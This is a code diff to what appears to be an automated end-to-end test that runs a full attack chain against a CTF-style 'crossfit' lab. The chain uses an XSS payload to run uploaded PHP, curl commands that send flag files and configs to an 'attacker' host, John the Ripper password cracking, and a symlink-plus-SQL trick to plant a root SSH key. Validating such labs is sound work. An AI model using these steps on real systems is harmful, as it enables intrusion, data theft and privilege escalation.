@@ -24,6 +24,7 @@ EXPECTED = {
     "root": os.environ["EXPECTED_ROOT_FLAG"],
 }
 CALLBACK_PORT = 9090
+ROOT_KEY_COMMENT = "ttp-crossfit-e2e"
 received = {}
 events = {
     "portal": threading.Event(),
@@ -34,6 +35,7 @@ events = {
     "web": threading.Event(),
     "ansible": threading.Event(),
     "dbconfig": threading.Event(),
+    "runtime": threading.Event(),
     "stage": threading.Event(),
 }
 stage_meta = {}
@@ -88,7 +90,10 @@ class Callback(http.server.BaseHTTPRequestHandler):
 
 
 def make_root_stage_script():
-    public_key = Path("/tmp/ttp-crossfit-key.pub").read_text(encoding="utf-8").strip()
+    public_key_fields = Path("/tmp/ttp-crossfit-key.pub").read_text(encoding="utf-8").strip().split()
+    if len(public_key_fields) < 2 or public_key_fields[0] != "ssh-ed25519":
+        raise AssertionError("The generated root key is not a valid Ed25519 public key")
+    key_type, key_blob = public_key_fields[:2]
     db_user = shlex.quote(db_credentials["user"])
     db_password = shlex.quote(db_credentials["password"])
     return f"""#!/bin/bash
@@ -98,7 +103,7 @@ read -r next_ts rand_num < <(python3 -c 'import ctypes,time; n=int(time.time());
 id=223
 digest=$(printf '%s' "$rand_num$id" | md5sum | cut -d' ' -f1)
 ln -sfn /root/.ssh/authorized_keys "/var/local/$digest"
-MYSQL_PWD={db_password} mysql --protocol=socket -u {db_user} crossfit -e "INSERT INTO messages (id,name,email,message) VALUES ($id,'ssh-ed25519','nobody@nothing','{public_key}')"
+MYSQL_PWD={db_password} mysql --protocol=socket -u {db_user} crossfit -e "INSERT INTO messages (id,name,email,message) VALUES ($id,'{key_type}','{ROOT_KEY_COMMENT}','{key_blob}')"
 curl -fsS "http://attacker:{CALLBACK_PORT}/stage-ready?next=$next_ts&hash=$digest" >/dev/null
 """
 
@@ -167,20 +172,34 @@ def ssh_run(user, password, command, timeout=25):
 
 
 def crack_hank_password(hash_value):
+    formats = subprocess.run(
+        ["john", "--list=formats"],
+        text=True,
+        capture_output=True,
+        timeout=10,
+        check=False,
+    )
+    supported_formats = set(re.split(r"[\\s,]+", formats.stdout))
+    if formats.returncode != 0 or "sha512crypt" not in supported_formats:
+        raise AssertionError(
+            "The attacker image must provide John Jumbo with sha512crypt support; "
+            + formats.stdout[-500:] + formats.stderr[-500:]
+        )
+
     hash_file = Path("/tmp/hank.hash")
     pot_file = Path("/tmp/john.pot")
-    hash_file.write_text("hank:" + hash_value + "\n", encoding="utf-8")
-    subprocess.run(
+    hash_file.write_text("hank:" + hash_value + "\\n", encoding="utf-8")
+    crack = subprocess.run(
         [
             "john", "--format=sha512crypt", "--wordlist=/opt/wordlist.txt",
             "--pot=" + str(pot_file), str(hash_file),
         ],
-        check=False,
-        stdout=subprocess.DEVNULL,
-        stderr=subprocess.DEVNULL,
+        text=True,
+        capture_output=True,
         timeout=30,
+        check=False,
     )
-    shown = subprocess.run(
+    shown_result = subprocess.run(
         [
             "john", "--show", "--format=sha512crypt",
             "--pot=" + str(pot_file), str(hash_file),
@@ -188,11 +207,16 @@ def crack_hank_password(hash_value):
         text=True,
         capture_output=True,
         timeout=15,
-        check=True,
-    ).stdout
-    match = re.search(r"^hank:([^:]+):", shown, re.M)
+        check=False,
+    )
+    match = re.search(r"^hank:([^:]+):", shown_result.stdout, re.M)
     if not match:
-        raise AssertionError("The provisioning hash did not crack with the test wordlist")
+        raise AssertionError(
+            "The provisioning SHA-512-crypt hash did not crack with the test wordlist. "
+            + f"john exit={crack.returncode}; stdout={crack.stdout[-500:]}; stderr={crack.stderr[-500:]}; "
+            + f"show exit={shown_result.returncode}; stdout={shown_result.stdout[-500:]}; "
+            + f"stderr={shown_result.stderr[-500:]}"
+        )
     return match.group(1)
 
 
@@ -310,6 +334,16 @@ def main():
 
     print("[4/8] Use a second browser review to execute the uploaded PHP as www-data", flush=True)
     command = (
+        "if [ -r /opt/crossfit/scripts/entrypoint.sh ] || "
+        "[ -r /opt/crossfit/scripts/healthcheck.sh ] || "
+        "[ -r /opt/crossfit/sql/init.sql ] || "
+        "[ -r /opt/crossfit/bot/review.py ] || "
+        "[ -r /opt/crossfit/flags/root.txt ] || "
+        "[ -r /opt/crossfit/flags/user.txt ] || "
+        "[ -r /opt/crossfit/flags/web.txt ] || "
+        "[ -e /opt/crossfit/SOURCE-LOCK.md ]; then printf 'leak'; "
+        "else printf 'clean'; fi | "
+        "curl -fsS --data-binary @- http://attacker:9090/runtime; "
         "curl -fsS --data-binary @/opt/ironpulse/flags/web.txt http://attacker:9090/web; "
         "curl -fsS --data-binary @/etc/ansible/playbooks/adduser_hank.yml http://attacker:9090/ansible; "
         "curl -fsS --data-binary @/var/www/gym/db.php http://attacker:9090/dbconfig"
@@ -319,8 +353,9 @@ def main():
         "+encodeURIComponent(" + json.dumps(command) + "),{mode:'no-cors'}).catch(()=>{});</script>"
     )
     submit_review("IronPulseReview " + js, "<script>please review this request</script>")
-    for name in ("web", "ansible", "dbconfig"):
+    for name in ("web", "ansible", "dbconfig", "runtime"):
         wait_for(events[name], "the uploaded PHP callback " + name)
+    assert received["runtime"].decode().strip() == "clean", "www-data can read an internal build or seed artifact"
     assert received["web"].decode().strip() == EXPECTED["web"]
     ansible_text = received["ansible"].decode("utf-8", "replace")
     hash_match = re.search(r"password:\s*'(\$6\$[^']+)'", ansible_text)
@@ -335,6 +370,18 @@ def main():
     hank_password = crack_hank_password(hash_match.group(1))
     user_flag = ssh_run("hank", hank_password, "cat /home/hank/user.txt").strip()
     assert user_flag == EXPECTED["user"]
+    ssh_run(
+        "hank",
+        hank_password,
+        "test ! -r /opt/crossfit/scripts/entrypoint.sh && "
+        "test ! -r /opt/crossfit/scripts/healthcheck.sh && "
+        "test ! -r /opt/crossfit/sql/init.sql && "
+        "test ! -r /opt/crossfit/bot/review.py && "
+        "test ! -r /opt/crossfit/flags/root.txt && "
+        "test ! -r /opt/crossfit/flags/user.txt && "
+        "test ! -r /opt/crossfit/flags/web.txt && "
+        "test ! -e /opt/crossfit/SOURCE-LOCK.md",
+    )
     account_config = ssh_run(
         "hank",
         hank_password,
@@ -361,14 +408,27 @@ def main():
     print("[7/8] Verify the real php-shellcommand 1.6.0 command execution as isaac and stage the privileged archive write", flush=True)
     key_path = Path("/tmp/ttp-crossfit-key")
     subprocess.run(
-        ["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", str(key_path)],
+        ["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-C", ROOT_KEY_COMMENT, "-f", str(key_path)],
         check=True,
         stdout=subprocess.DEVNULL,
         stderr=subprocess.DEVNULL,
     )
-    Path("/tmp/ttp-crossfit-key.pub").write_text(
-        key_path.with_suffix(".pub").read_text(encoding="utf-8"),
+    public_key_line = key_path.with_suffix(".pub").read_text(encoding="utf-8").strip()
+    public_key_fields = public_key_line.split()
+    if len(public_key_fields) < 2 or public_key_fields[0] != "ssh-ed25519":
+        raise AssertionError("ssh-keygen did not produce an Ed25519 public key")
+    Path("/tmp/ttp-crossfit-key.pub").write_text(public_key_line + "\\n", encoding="utf-8")
+    authorized_keys_candidate = Path("/tmp/ttp-crossfit-authorized_keys")
+    authorized_keys_candidate.write_text(
+        f"{public_key_fields[0]} {public_key_fields[1]} {ROOT_KEY_COMMENT}\\n",
         encoding="utf-8",
+    )
+    subprocess.run(
+        ["ssh-keygen", "-lf", str(authorized_keys_candidate)],
+        check=True,
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.PIPE,
+        text=True,
     )
     wait_for(events["stage"], "the scheduled newsletter command execution as isaac", timeout=100)
     next_run = stage_meta["next"]
